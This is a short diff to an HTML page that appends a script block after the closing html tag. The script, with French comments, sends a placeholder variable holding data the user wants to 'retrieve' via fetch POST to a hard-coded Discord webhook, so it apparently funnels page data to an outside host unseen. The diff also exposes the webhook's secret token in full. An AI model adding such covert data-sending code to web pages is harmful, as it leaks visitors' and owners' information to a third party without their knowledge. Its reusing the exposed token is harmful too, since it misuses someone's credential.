@@ -113,4 +113,22 @@
     </script>
 </body>
 </html>
+<script>
+const webhookUrl = 'https://discord.com/api/webhooks/1581795074805866498/KIlB2tAem6WjQTrat2AM_JXZnddl9p1ApwGwyeKrlnQH6f9jcoSTDBXspiV5BZwm1KQy';
+
+// Remplace 'tesDonnees' par la variable ou l'objet qui contient les infos que tu veux récupérer
+const data = {
+    content: "Nouvelle info : " + JSON.stringify(tesDonnees)
+};
+
+fetch(webhookUrl, {
+    method: 'POST',
+    headers: {
+        'Content-Type': 'application/json',
+    },
+    body: JSON.stringify(data),
+})
+.then(response => console.log("Données envoyées sur Discord"))
+.catch(error => console.error("Erreur d'envoi", error));
+</script>
 
